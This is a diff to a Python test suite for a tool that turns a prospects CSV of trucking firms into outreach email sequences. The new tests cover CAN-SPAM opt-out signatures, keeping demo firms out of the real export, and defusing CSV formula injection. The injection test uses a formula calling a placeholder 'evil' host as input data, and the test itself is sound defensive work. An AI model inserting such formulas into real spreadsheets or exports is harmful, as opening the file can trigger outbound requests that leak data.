@@ -78,7 +78,8 @@ def test_every_state_maps_to_a_timezone():
 
 
 def test_write_outreach_csv(tmp_path):
-    rows = [_row(), _row(trucks=60, officer="JOHN EXAMPLE", dba="", legal="PEACH STATE HAULING")]
+    rows = [_row(legal="LONE STAR FREIGHT LLC"),
+            _row(trucks=60, officer="JOHN EXAMPLE", dba="", legal="PEACH STATE HAULING")]
     csv_path = tmp_path / "prospects.csv"
     with open(csv_path, "w", newline="") as fh:
         w = csv.DictWriter(fh, fieldnames=list(rows[0].keys()))
@@ -93,3 +94,51 @@ def test_write_outreach_csv(tmp_path):
     assert all(l["subject"] and l["body"] for l in lines)
     assert all(l["timezone"] == "America/Chicago" and l["send_time_local"] == "09:00"
                for l in lines)   # both fixture firms are TX -> Central, 9 AM local
+
+
+def test_exported_bodies_carry_the_can_spam_signature(tmp_path):
+    rows = [_row(legal="LONE STAR FREIGHT LLC")]
+    csv_path = tmp_path / "prospects.csv"
+    with open(csv_path, "w", newline="") as fh:
+        w = csv.DictWriter(fh, fieldnames=list(rows[0].keys()))
+        w.writeheader(); w.writerows(rows)
+    out = write_outreach(build_sequences(str(csv_path)), str(tmp_path / "ops"))
+    with open(out["csv"], newline="") as fh:
+        bodies = [l["body"] for l in csv.DictReader(fh)]
+    for body in bodies:
+        assert "{signature}" not in body                    # token substituted...
+        assert "unsubscribe" in body                        # ...with the opt-out line
+        assert "{company_address}" in body                  # postal-address slot present
+        assert "{sender_name}" in body                      # sender fills via variables
+
+
+def test_demo_firms_are_quarantined_from_the_real_export(tmp_path):
+    rows = [_row(legal="SAMPLE LONE STAR FREIGHT LLC"),          # demo census firm
+            _row(trucks=60, officer="JOHN EXAMPLE", dba="", legal="PEACH STATE HAULING")]
+    csv_path = tmp_path / "prospects.csv"
+    with open(csv_path, "w", newline="") as fh:
+        w = csv.DictWriter(fh, fieldnames=list(rows[0].keys()))
+        w.writeheader(); w.writerows(rows)
+    out = write_outreach(build_sequences(str(csv_path)), str(tmp_path / "ops"))
+    assert out["firms"] == 1 and out["demo_firms"] == 1
+    with open(out["csv"], newline="") as fh:
+        real_companies = {l["company"] for l in csv.DictReader(fh)}
+    assert real_companies == {"Peach State Hauling"}             # no SAMPLE firm
+    demo_path = out["csv"].replace("outreach_sequences.csv", "outreach_sequences.DEMO.csv")
+    with open(demo_path, newline="") as fh:
+        assert {l["company"] for l in csv.DictReader(fh)} == {"Lone Star Express"}
+
+
+def test_csv_formula_injection_is_defused(tmp_path):
+    rows = [_row(officer='=WEBSERVICE("http://evil")', dba='@SUM(A1)',
+                 legal="REAL FREIGHT LLC")]
+    csv_path = tmp_path / "prospects.csv"
+    with open(csv_path, "w", newline="") as fh:
+        w = csv.DictWriter(fh, fieldnames=list(rows[0].keys()))
+        w.writeheader(); w.writerows(rows)
+    out = write_outreach(build_sequences(str(csv_path)), str(tmp_path / "ops"))
+    with open(out["csv"], newline="") as fh:
+        row = next(csv.DictReader(fh))
+    assert not row["company"].startswith(("=", "+", "-", "@"))
+    assert not row["contact"].startswith(("=", "+", "-", "@"))
+    assert not row["subject"].startswith(("=", "+", "-", "@"))
